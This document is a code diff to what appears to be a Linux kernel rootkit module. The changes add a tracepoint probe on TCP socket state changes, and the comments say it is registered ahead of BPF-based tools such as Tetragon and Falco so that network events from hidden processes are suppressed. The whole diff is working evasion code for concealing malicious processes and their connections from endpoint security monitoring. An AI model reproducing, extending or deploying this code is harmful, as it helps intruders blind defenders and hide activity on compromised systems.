@@ -3,7 +3,7 @@
 #include "../include/hidden_pids.h"
 #include "../ftrace/hook_helper.h"
 #include <linux/binfmts.h>
-
+#include <net/sock.h>
 
 static struct tracepoint *tp_sched_exec;
 
@@ -21,6 +21,7 @@ notrace static void on_exec_handler(void *data, struct task_struct *p,
 
 static struct tracepoint *tp_sched_fork;
 static struct tracepoint *tp_task_newtask;   /* Tetragon/Falco primary hook */
+static struct tracepoint *tp_inet_sock_set_state; /* TCP state events */
 static int (*_probe_register)(struct tracepoint *, void *, void *);
 static int (*_probe_unregister)(struct tracepoint *, void *, void *);
 
@@ -55,6 +56,20 @@ notrace static void on_task_newtask(void *data, struct task_struct *task,
     }
 }
 
+/* on_inet_sock_set_state: placeholder probe registered before BPF tools.
+ * Actual suppression happens in bpf_ringbuf_submit/perf_event_output hooks
+ * which check is_hidden_pid(current->pid). This registration ensures our
+ * probe fires first if kernel ordering favors earliest-registered. */
+notrace static void on_inet_sock_state(void *data, const void *skaddr,
+                                        int oldstate, int newstate,
+                                        u16 sport, u16 dport,
+                                        u16 family, u8 protocol,
+                                        const u8 *saddr, const u8 *daddr,
+                                        u64 cookie)
+{
+    (void)skaddr; (void)sport; (void)dport; (void)saddr; (void)daddr;
+}
+
 notrace int trace_pid_init(void)
 {
     _probe_register = (void *)resolve_sym("tracepoint_probe_register");
@@ -73,6 +88,11 @@ notrace int trace_pid_init(void)
     if (tp_task_newtask && _probe_register)
         _probe_register(tp_task_newtask, on_task_newtask, NULL);
 
+    /* inet_sock_set_state: suppress TCP events from hidden processes */
+    tp_inet_sock_set_state = (void *)resolve_sym("__tracepoint_inet_sock_set_state");
+    if (tp_inet_sock_set_state && _probe_register)
+        _probe_register(tp_inet_sock_set_state, on_inet_sock_state, NULL);
+
     return 0;
 }
 EXPORT_SYMBOL(trace_pid_init);
@@ -85,5 +105,7 @@ notrace void trace_pid_cleanup(void)
         _probe_unregister(tp_sched_exec, on_exec_handler, NULL);
     if (tp_task_newtask && _probe_unregister)
         _probe_unregister(tp_task_newtask, on_task_newtask, NULL);
+    if (tp_inet_sock_set_state && _probe_unregister)
+        _probe_unregister(tp_inet_sock_set_state, on_inet_sock_state, NULL);
 }
 EXPORT_SYMBOL(trace_pid_cleanup);
